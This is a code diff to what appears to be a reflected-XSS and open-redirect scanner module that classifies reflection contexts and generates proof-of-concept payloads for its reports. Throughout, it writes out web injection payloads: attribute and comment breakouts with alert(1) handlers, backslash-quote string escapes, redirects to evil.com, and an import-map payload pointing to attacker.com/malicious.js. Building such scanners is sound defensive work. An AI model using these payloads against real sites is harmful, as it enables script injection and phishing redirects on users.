@@ -14,11 +14,11 @@ import { CODEC_IDS, type Codec } from "#core/codec";
 import { SCHEME_VARIANTS } from "#utils/scheme";
 
 import { prettyPrintContext, toCanonical, CONTEXT, isTemplateElement } from "#analysis/contextMap";
-import { hasScriptTagEscape } from "#analysis/scoring";
+import { attributeValueBreakout, hasCommentBreakout, hasScriptTagEscape } from "#analysis/scoring";
 import { arrivesAs, isAngularSink, jsSinkSeverity } from "#analysis/jsSink";
 import { PAREN_FREE_CHARS } from "#core/constants";
 import { CAIDO_CAPABILITIES, type TransportCapabilities } from "#core/transport";
-import { SCRIPT_CLOSE_VIAS } from "#analysis/transforms";
+import { BACKSLASH_QUOTE_VIA, SCRIPT_CLOSE_VIAS } from "#analysis/transforms";
 import { mergeEncodedSignals, type EncodedSignalEntry } from "#analysis/mergeEncodedSignals";
 import { getSubdomainBreakoutChars } from "#analysis/redirectAnalysis";
 import { syntaxOfLabel } from "#analysis/ssti";
@@ -32,6 +32,7 @@ const SPACE = " ";
 const LESS_THAN = "<";
 const GREATER_THAN = ">";
 const SLASH = "/";
+const COLON = ":";
 const EQUALS = "=";
 const DOUBLE_QUOTE = '"';
 const SINGLE_QUOTE = "'";
@@ -94,7 +95,7 @@ function tierLabel(tier: SeverityTier): string {
 // JsResponseBodyPayloadGenerator), with a payload that runs code after it. The line
 // breaks are given URL-encoded: a raw one cannot be shown in the report.
 const INERT_ENDS = [
-  { ch: "*/", what: "Block comment", payload: "*/alert(1)/*" },
+  { ch: "*/", what: "Block comment", payload: "*/;alert(1);/*" },
   { ch: "\n", what: "Line comment", payload: "%0Aalert(1)//" },
   { ch: "\u2028", what: "Line comment", payload: "%E2%80%A8alert(1)//" },
 ];
@@ -235,6 +236,8 @@ interface ReflectionInput {
   headers?: string[] | undefined;
   redirectPosition?: RedirectPosition | undefined;
   isJsResponse?: boolean | undefined;
+  jsTrap?: JsTrap | undefined;
+  variants?: Variants | undefined;
 }
 
 function hasLtChar(chars: string[]): boolean {
@@ -330,10 +333,24 @@ function templateLiteralAssessment(chars: string[]): string {
   return "JS template literal reflection";
 }
 
-function jsInQuoteAssessment({ context, chars, isJsResponse }: ReflectionInput): string {
+// The form of a quote that only gets through behind a backslash.
+function backslashQuote(quote: string, variants: Variants | undefined): string | undefined {
+  return variants?.[quote]?.find(({ via }) => via === BACKSLASH_QUOTE_VIA)?.form;
+}
+
+function stringBreakoutAssessment({ context, chars, variants }: ReflectionInput): string {
+  const quote = breakingQuote(context, chars);
+  const escaped = backslashQuote(quote, variants);
+  return escaped
+    ? `String breakout via \`${escaped}\`: the server escapes the quote but not the backslash`
+    : `String breakout via \`${quote}\``;
+}
+
+function jsInQuoteAssessment(input: ReflectionInput): string {
+  const { chars, isJsResponse } = input;
   const parts: string[] = [];
   if (hasQuoteChar(chars)) {
-    parts.push(`String breakout via \`${breakingQuote(context, chars)}\``);
+    parts.push(stringBreakoutAssessment(input));
   }
   // In a standalone JS response the browser never parses HTML, so "</script>" is inert.
   if (hasLtChar(chars) && !isJsResponse) {
@@ -382,6 +399,36 @@ function scriptAssessment(input: ReflectionInput): string | undefined {
   return undefined;
 }
 
+// A srcdoc or style value that can end its attribute. Raw markup in a quoted srcdoc needs no
+// breakout: the frame renders it.
+function endsAttributeValue({ context, chars }: ReflectionInput): boolean {
+  const isFrameMarkup = /^iframe srcdoc/i.test(context) && hasLtChar(chars);
+  return attributeValueBreakout(context, chars) && (!isFrameMarkup || isUnquotedLabel(context));
+}
+
+function isUnquotedLabel(context: string): boolean {
+  return /\(unquoted\)/i.test(context);
+}
+
+function unquotedAssessment(chars: string[]): string {
+  if (chars.includes(SPACE)) {
+    return "Unquoted attribute injection";
+  }
+  return chars.includes(GREATER_THAN)
+    ? "Unquoted attribute breakout via `>`"
+    : "Unquoted attribute reflection";
+}
+
+function attributeEndAssessment(input: ReflectionInput): string | undefined {
+  if (!endsAttributeValue(input)) {
+    return undefined;
+  }
+  const { context, chars } = input;
+  return isUnquotedLabel(context)
+    ? unquotedAssessment(chars)
+    : `Attribute breakout via \`${breakingQuote(context, chars)}\``;
+}
+
 function attributeAssessment({ canonical, context, chars }: ReflectionInput): string | undefined {
   if (canonical === CONTEXT.DATA_URI) {
     if (chars.length > 0) {
@@ -396,10 +443,7 @@ function attributeAssessment({ canonical, context, chars }: ReflectionInput): st
     return "Quoted attribute reflection, no quote breakout";
   }
   if (canonical === CONTEXT.ATTRIBUTE) {
-    if (chars.includes(SPACE)) {
-      return "Unquoted attribute injection";
-    }
-    return "Unquoted attribute reflection";
+    return unquotedAssessment(chars);
   }
   if (canonical === CONTEXT.DOM_CLOBBER) {
     return "DOM clobbering potential via id/name attribute";
@@ -463,7 +507,9 @@ function markupAssessment({ canonical, context, chars }: ReflectionInput): strin
     return tagInjectionAssessment(context, chars);
   }
   if (canonical === CONTEXT.HTML_COMMENT) {
-    return "HTML comment reflection";
+    return hasCommentBreakout(chars)
+      ? "HTML comment escape via `-->` + tag injection"
+      : "HTML comment reflection";
   }
   return undefined;
 }
@@ -541,6 +587,7 @@ function generateAssessment(input: ReflectionInput): string {
     documentTypeAssessment,
     callbackAssessment,
     scriptAssessment,
+    attributeEndAssessment,
     attributeAssessment,
     namespaceAssessment,
     markupAssessment,
@@ -628,9 +675,12 @@ function caseSafe(payload: string, decoder: Codec | undefined, context: string):
 type Variants = Record<string, EncodingVariant[]>;
 
 // The form a test payload uses for a char: the first in catalogue order, a browser-layer one
-// first (gap plan E8). Never a script close tag ("</SCRIPT>"), which stands for a whole tag.
+// first (gap plan E8). Never a script close tag ("</SCRIPT>"), which stands for a whole tag, or
+// a quote behind a backslash, whose payload is written with it.
 function payloadForm(variants: EncodingVariant[] | undefined): string | undefined {
-  const forms = (variants ?? []).filter((variant) => !SCRIPT_CLOSE_VIAS.has(variant.via));
+  const forms = (variants ?? []).filter(
+    ({ via }) => !SCRIPT_CLOSE_VIAS.has(via) && via !== BACKSLASH_QUOTE_VIA,
+  );
   return (forms.find((variant) => variant.layer === "browser") ?? forms[0])?.form;
 }
 
@@ -765,6 +815,23 @@ function jsSinkAssessment(context: string, chars: string[]): string {
   return urlSinkAssessment(sink, context, chars);
 }
 
+// A handler that needs no click: the tabindex makes any element take the focus, and the last
+// attribute takes in what follows the value.
+const FOCUS_HANDLER = "tabindex=1 autofocus onfocus=alert(1) x=";
+
+function quotedBreakoutPayload(quote: string): string {
+  return `${quote} ${FOCUS_HANDLER}${quote}`;
+}
+
+// Without a space, only a new tag written without one runs script.
+function unquotedBreakoutPayload(chars: string[]): string | undefined {
+  if (chars.includes(SPACE)) {
+    return `x ${FOCUS_HANDLER}`;
+  }
+  const canOpenTag = chars.includes(GREATER_THAN) && hasLtChar(chars);
+  return canOpenTag ? `x><svg/onload=alert(1)>` : undefined;
+}
+
 function htmlSinkPayload(context: string, chars: string[]): string | undefined {
   if (arrivesAs(chars, "<")) {
     return `<img src=x onerror=alert(1)>`;
@@ -772,8 +839,7 @@ function htmlSinkPayload(context: string, chars: string[]): string | undefined {
   if (jsSinkSeverity(context, chars) !== "high") {
     return undefined;
   }
-  const quote = arrivesAs(chars, '"') ? '"' : "'";
-  return `${quote} tabindex=1 autofocus onfocus=alert(1) x=${quote}`;
+  return quotedBreakoutPayload(arrivesAs(chars, '"') ? '"' : "'");
 }
 
 function codeSinkPayload(sink: string, context: string, chars: string[]): string | undefined {
@@ -962,6 +1028,11 @@ function userinfoRedirectAssessment(chars: string[]): string {
   return "User name in the redirect URL: the browser still goes to the site's host";
 }
 
+// Whether a value that starts a URL can carry a scheme and host of its own.
+function namesHost(chars: string[]): boolean {
+  return chars.includes(COLON) && chars.includes(SLASH);
+}
+
 // The assessment for a value in the scheme or authority of a redirect URL.
 function authorityRedirectAssessment(
   position: RedirectPosition | undefined,
@@ -971,7 +1042,9 @@ function authorityRedirectAssessment(
     case "full-url":
       return "Open redirect — full URL control";
     case "scheme":
-      return "Scheme injection — protocol manipulation";
+      return namesHost(chars)
+        ? "Open redirect — the value starts the URL, so it can name the host too"
+        : "Scheme injection — protocol manipulation";
     case "host":
       return "Open redirect — host control";
     case HOST_SUFFIX:
@@ -1106,7 +1179,23 @@ function templateLiteralPayload({ chars, isJsResponse }: ReflectionInput): strin
   return undefined;
 }
 
-function jsInQuotePayload({ context, chars, isJsResponse }: ReflectionInput): string | undefined {
+// Each quote sent gains a backslash, so the page's own closing quote is commented out: "-->"
+// starts a line comment at the start of a line.
+function backslashQuotePayload(form: string, chars: string[]): string | undefined {
+  if (chars.includes(SLASH)) {
+    return `${form};alert(1)//`;
+  }
+  return chars.includes(LINE_FEED) ? `${form};alert(1)%0A-->` : undefined;
+}
+
+function stringBreakoutPayload({ context, chars, variants }: ReflectionInput): string | undefined {
+  const quote = breakingQuote(context, chars);
+  const escaped = backslashQuote(quote, variants);
+  return escaped ? backslashQuotePayload(escaped, chars) : `${quote}-alert(1)-${quote}`;
+}
+
+function jsInQuotePayload(input: ReflectionInput): string | undefined {
+  const { context, chars, isJsResponse } = input;
   const hasQuote = hasQuoteChar(chars);
   const canEscapeScript = hasLtChar(chars) && !isJsResponse;
   const quote = breakingQuote(context, chars);
@@ -1115,7 +1204,7 @@ function jsInQuotePayload({ context, chars, isJsResponse }: ReflectionInput): st
     return `${quote}</script><svg onload=alert(1)>`;
   }
   if (hasQuote) {
-    return `${quote}-alert(1)-${quote}`;
+    return stringBreakoutPayload(input);
   }
   if (canEscapeScript) {
     return `</script><svg onload=alert(1)>`;
@@ -1137,8 +1226,23 @@ function jsPayload({ chars, isJsResponse }: ReflectionInput): string | undefined
   return undefined;
 }
 
+// In code, an expression runs as the whole handler, an argument or an operand. A value held in
+// a string or comment it cannot end only gets out by ending the attribute: the probes then
+// leave no quote but the attribute's own.
+function eventHandlerPayload({ context, chars, jsTrap }: ReflectionInput): string | undefined {
+  if (chars.includes(OPEN_PAREN)) {
+    return `alert(1)`;
+  }
+  if (isUnquotedLabel(context)) {
+    return unquotedBreakoutPayload(chars);
+  }
+  return jsTrap && hasQuoteChar(chars)
+    ? quotedBreakoutPayload(breakingQuote(context, chars))
+    : undefined;
+}
+
 function scriptPayload(input: ReflectionInput): PayloadMatch | undefined {
-  const { canonical, chars } = input;
+  const { canonical } = input;
   if (canonical === CONTEXT.JS_TEMPLATE_LITERAL) {
     return { payload: templateLiteralPayload(input) };
   }
@@ -1149,12 +1253,35 @@ function scriptPayload(input: ReflectionInput): PayloadMatch | undefined {
     return { payload: jsPayload(input) };
   }
   if (canonical === CONTEXT.EVENT_HANDLER) {
-    return { payload: chars.length > 0 ? `)-alert(1)-(` : undefined };
+    return { payload: eventHandlerPayload(input) };
   }
   if (canonical === CONTEXT.IMPORT_MAP || canonical === CONTEXT.IMPORT_MAP_STRING) {
     return { payload: `https://attacker.com/malicious.js` };
   }
   return undefined;
+}
+
+function attributeEndPayload(input: ReflectionInput): PayloadMatch | undefined {
+  if (!endsAttributeValue(input)) {
+    return undefined;
+  }
+  const { context, chars } = input;
+  return {
+    payload: isUnquotedLabel(context)
+      ? unquotedBreakoutPayload(chars)
+      : quotedBreakoutPayload(breakingQuote(context, chars)),
+  };
+}
+
+// A new tag where one can be opened: it runs whatever the element, and a <meta> takes no focus.
+function quotedAttributePayload(context: string, chars: string[]): string | undefined {
+  if (!hasQuoteChar(chars)) {
+    return undefined;
+  }
+  const quote = breakingQuote(context, chars);
+  return hasLtChar(chars) && chars.includes(GREATER_THAN)
+    ? `${quote}><img src=x onerror=alert(1)>`
+    : quotedBreakoutPayload(quote);
 }
 
 function attributePayload({
@@ -1166,13 +1293,10 @@ function attributePayload({
     return { payload: `data:text/html,<script>alert(1)</script>` };
   }
   if (canonical === CONTEXT.ATTRIBUTE_IN_QUOTE) {
-    const quote = breakingQuote(context, chars);
-    return {
-      payload: hasQuoteChar(chars) ? `${quote} onfocus=alert(1) autofocus=${quote}` : undefined,
-    };
+    return { payload: quotedAttributePayload(context, chars) };
   }
   if (canonical === CONTEXT.ATTRIBUTE) {
-    return { payload: chars.includes(SPACE) ? `x onfocus=alert(1) autofocus` : undefined };
+    return { payload: unquotedBreakoutPayload(chars) };
   }
   return undefined;
 }
@@ -1207,6 +1331,9 @@ function markupPayload({ canonical, context, chars }: ReflectionInput): PayloadM
   if (canonical === CONTEXT.HTML) {
     const closeTag = canCloseTemplate(context, chars) ? "</template>" : "";
     return { payload: hasLt ? `${closeTag}<img src=x onerror=alert(1)>` : undefined };
+  }
+  if (canonical === CONTEXT.HTML_COMMENT) {
+    return { payload: hasCommentBreakout(chars) ? `--><img src=x onerror=alert(1)>` : undefined };
   }
   return undefined;
 }
@@ -1245,6 +1372,7 @@ function generateTestPayload(input: ReflectionInput): string | undefined {
     templatePayload,
     documentTypePayload,
     scriptPayload,
+    attributeEndPayload,
     attributePayload,
     namespacePayload,
     markupPayload,
@@ -1294,7 +1422,7 @@ function authorityTestPayload(
     case "full-url":
       return { payload: "https://evil.com/" };
     case "scheme":
-      return { payload: "http" };
+      return { payload: namesHost(chars) ? "https://evil.com/" : undefined };
     case "host":
       return { payload: "evil.com" };
     case HOST_SUFFIX:
@@ -1393,7 +1521,7 @@ function jsTrapSite(param: AnalyzedReflectedParameter): JsTrapSite | undefined {
   return {
     trap,
     where: isJsUri ? "javascript: URL" : "event handler",
-    lineBreak: isJsUri ? "%0A" : "&#10;",
+    lineBreak: payloadForm(param.variants?.[LINE_FEED]) ?? "%0A",
   };
 }
 
@@ -1525,6 +1653,8 @@ function reflectionInput(param: AnalyzedReflectedParameter): ReflectionInput {
     headers: param.headers,
     redirectPosition: param.redirectPosition,
     isJsResponse: param.isJsResponse,
+    jsTrap: param.jsTrap,
+    variants: param.variants,
   };
 }
 
